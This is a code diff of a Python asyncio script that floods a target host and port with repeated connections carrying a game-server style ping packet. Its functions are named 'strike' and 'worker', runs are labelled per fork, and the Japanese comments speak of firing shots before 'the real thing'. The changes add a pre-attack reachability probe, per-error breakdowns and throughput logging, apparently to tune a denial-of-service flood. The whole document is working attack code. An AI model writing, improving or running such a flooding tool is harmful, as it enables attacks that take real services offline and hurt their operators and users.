@@ -34,7 +34,6 @@ def _fork_name():
 
 FORK = _fork_name()
 commands = queue.Queue()
-PING = b""
 
 
 def log(msg):
@@ -80,6 +79,9 @@ def build_ping_packet():
     return varint(len(body)) + body + b"\x01\x00"
 
 
+PING = build_ping_packet()
+
+
 def resolve_ip():
     try:
         return socket.getaddrinfo(TARGET_HOST, TARGET_PORT, socket.AF_INET, socket.SOCK_STREAM)[0][4][0]
@@ -88,16 +90,22 @@ def resolve_ip():
 
 
 def new_stats():
-    return {"sent": 0, "ok": 0, "err": 0}
+    return {"sent": 0, "ok": 0, "err": 0, "connected": 0, "kinds": {}}
+
+
+def bump(stats, key):
+    stats["kinds"][key] = stats["kinds"].get(key, 0) + 1
 
 
 async def ping_once(ip, stats):
     stats["sent"] += 1
     try:
         reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, TARGET_PORT), TIMEOUT)
-    except Exception:
+    except Exception as e:
         stats["err"] += 1
+        bump(stats, "connect:" + type(e).__name__)
         return
+    stats["connected"] += 1
     try:
         writer.write(PING)
         await writer.drain()
@@ -111,8 +119,10 @@ async def ping_once(ip, stats):
             stats["ok"] += 1
         else:
             stats["err"] += 1
-    except Exception:
+            bump(stats, "read:empty" if not data else "read:%dB" % len(data))
+    except Exception as e:
         stats["err"] += 1
+        bump(stats, "read:" + type(e).__name__)
     finally:
         try:
             writer.transport.abort()
@@ -123,6 +133,10 @@ async def ping_once(ip, stats):
 async def worker(deadline, stats, ip):
     while time.time() < deadline:
         await ping_once(ip, stats)
+
+
+def kinds_str(stats, n=4):
+    return " ".join("%s=%d" % kv for kv in sorted(stats["kinds"].items(), key=lambda kv: -kv[1])[:n])
 
 
 async def strike(start, duration):
@@ -137,6 +151,14 @@ async def strike(start, duration):
     deadline = start + duration
     ip = resolve_ip()
     stats = new_stats()
+
+    # 本番の前に1本ずつ3回だけ撃って、そもそも届くのかを確認する
+    probe = new_stats()
+    for _ in range(3):
+        await ping_once(ip, probe)
+        await asyncio.sleep(0.3)
+    log("事前probe(1本ずつ×3): ok=%d err=%d %s" % (probe["ok"], probe["err"], kinds_str(probe)))
+
     log("=== 開始: %s(%s):%d / %.0f 秒 / 同時 %d 接続 ===" % (TARGET_HOST, ip, TARGET_PORT, duration, workers))
     t0 = time.time()
     tasks = [asyncio.create_task(worker(deadline, stats, ip)) for _ in range(workers)]
@@ -147,12 +169,17 @@ async def strike(start, duration):
         if now - last_at >= 5 or now >= deadline:
             dt = max(0.001, now - last_at)
             ds = stats["sent"] - last_sent
-            log("  %4.0fs  送信 %d (%5.0f/s)  成功 %d  失敗 %d" % (now - t0, stats["sent"], ds / dt, stats["ok"], stats["err"]))
+            log("  %4.0fs  送信 %d (%5.0f/s) 接続 %d 成功 %d 失敗 %d  %s" % (
+                now - t0, stats["sent"], ds / dt, stats["connected"], stats["ok"], stats["err"], kinds_str(stats)))
             last_at, last_sent = now, stats["sent"]
     await asyncio.gather(*tasks, return_exceptions=True)
     el = max(0.001, time.time() - t0)
-    log("=== 終了: %.0f 秒 / 送信 %d (%.0f/s) / 成功 %d / 失敗 %d ===" % (el, stats["sent"], stats["sent"] / el, stats["ok"], stats["err"]))
-    summary("- [%s] 送信 %d / 成功 %d / 失敗 %d (%.0f 秒)" % (FORK, stats["sent"], stats["ok"], stats["err"], el))
+    log("=== 終了: %.0f 秒 / 送信 %d (%.0f/s) / 接続 %d / 成功 %d / 失敗 %d ===" % (
+        el, stats["sent"], stats["sent"] / el, stats["connected"], stats["ok"], stats["err"]))
+    if stats["kinds"]:
+        log("エラー内訳: " + kinds_str(stats, 8))
+    summary("- [%s] 送信 %d / 接続 %d / 成功 %d / 失敗 %d (%.0f 秒)" % (
+        FORK, stats["sent"], stats["connected"], stats["ok"], stats["err"], el))
 
 
 def watch_control():
@@ -242,5 +269,4 @@ async def main():
 
 
 if __name__ == "__main__":
-    PING = build_ping_packet()
     asyncio.run(main())
